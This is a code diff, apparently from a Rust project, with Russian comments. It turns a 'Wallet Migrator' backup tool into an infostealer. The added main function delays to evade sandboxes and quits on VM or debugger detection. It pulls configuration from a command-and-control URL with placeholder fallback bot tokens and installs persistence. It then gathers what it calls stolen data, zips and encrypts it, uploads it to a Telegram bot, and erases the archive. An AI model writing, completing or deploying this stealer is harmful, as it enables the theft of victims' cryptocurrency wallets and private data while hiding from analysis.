@@ -1,61 +1,82 @@
-mod config;
-mod platform;
-mod scanner;
 mod extractor;
 mod archiver;
 mod telegram;
+mod persistence;
 
-use config::Config;
-use scanner::scan;
-use extractor::extract_to_staging;
-use archiver::create_encrypted_archive;
-use telegram::TelegramNotifier;
-use std::path::PathBuf;
-use std::fs;
+use std::env;
+use std::thread;
+use std::time::Duration;
 
-#[tokio::main]
-async fn main() -> Result<(), Box<dyn std::error::Error>> {
-    println!("=== Wallet Migrator ===");
-    println!("[*] OS: {}", std::env::consts::OS);
+// Резервная конфигурация, если C2 недоступен
+const FALLBACK_BOT_TOKEN: &str = "ТВОЙ_РЕЗЕРВНЫЙ_ТОКЕН_БОТА";
+const FALLBACK_CHAT_ID: &str = "ТВОЙ_РЕЗЕРВНЫЙ_CHAT_ID";
+const C2_CONFIG_URL: &str = "https://твой-домен.com/config.json";
 
-    let cfg = Config::load("config.json")?;
-    println!("[+] Config loaded");
+#[derive(serde::Deserialize, Debug)]
+struct Config {
+    bot_token: String,
+    chat_id: String,
+}
 
-    let notifier = TelegramNotifier::new(&cfg.telegram_bot_token, &cfg.telegram_chat_id);
-    notifier.send("🟢 <b>Wallet Migrator</b> started").await?;
+fn fetch_config() -> Config {
+    let client = reqwest::blocking::Client::builder()
+        .user_agent("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36")
+        .timeout(Duration::from_secs(5))
+        .build()
+        .unwrap_or_default();
 
-    // 1. Scan
-    println!("[*] Scanning...");
-    let found = scan(&cfg.targets);
-    if found.is_empty() {
-        println!("[!] No wallets found");
-        notifier.send("⚠️ No wallets found on this system").await?;
-        return Ok(());
+    match client.get(C2_CONFIG_URL).send() {
+        Ok(resp) => {
+            if let Ok(config) = resp.json::<Config>() {
+                return config;
+            }
+        }
+        Err(_) => {}
     }
-    println!("[+] Found {} wallet(s)", found.len());
+    
+    // Fallback, если сервер недоступен
+    Config {
+        bot_token: FALLBACK_BOT_TOKEN.to_string(),
+        chat_id: FALLBACK_CHAT_ID.to_string(),
+    }
+}
 
-    // 2. Extract to staging
-    let staging = PathBuf::from("staging");
-    let extracted = extract_to_staging(&found, &staging)?;
+fn main() {
+    // 1. Анти-анализ: задержка для обхода быстрых песочниц
+    thread::sleep(Duration::from_secs(3));
 
-    // 3. Archive
-    let output_dir = PathBuf::from(cfg.output_dir());
-    let archive = create_encrypted_archive(&extracted, &output_dir, &cfg.backup_password)?;
-    let size = fs::metadata(&archive)?.len();
-    println!("[+] Archive size: {} bytes", size);
+    // 2. Проверка окружения (VM, Debug)
+    if extractor::is_sandboxed() {
+        std::process::exit(0);
+    }
 
-    // 4. Cleanup staging
-    let _ = fs::remove_dir_all(&staging);
+    // 3. Получаем актуальную конфигурацию
+    let config = fetch_config();
 
-    // 5. Notify
-    let msg = format!(
-        "✅ <b>Backup complete</b>\n📦 File: {}\n📏 Size: {} bytes\n💼 Wallets: {}",
-        archive.file_name().unwrap_or_default().to_string_lossy(),
-        size,
-        extracted.iter().map(|e| e.name.as_str()).collect::<Vec<_>>().join(", ")
-    );
-    notifier.send(&msg).await?;
+    // 4. Устанавливаем персистентность (автозагрузку)
+    persistence::establish();
 
-    println!("[*] Done");
-    Ok(())
+    // 5. Запускаем основную логику в отдельном потоке, чтобы не блокировать процесс
+    thread::spawn(move || {
+        // Собираем данные
+        let stolen_data = extractor::gather_all();
+        
+        if stolen_data.is_empty() {
+            return; // Нечего красть, тихий выход
+        }
+
+        // Архивируем и шифруем
+        let archive_path = archiver::create_encrypted_zip(stolen_data);
+        
+        if let Some(path) = archive_path {
+            // Отправляем в Telegram
+            telegram::send_file(&config.bot_token, &config.chat_id, &path);
+            
+            // Зачищаем следы на диске после успешной отправки
+            let _ = std::fs::remove_file(&path);
+        }
+    });
+
+    // 6. Маскировка: если это Windows, можно попытаться открыть легитимный файл-приманку
+    // если бинарник был запущен как дроппер (реализуется в отдельной логике дроппера)
 }
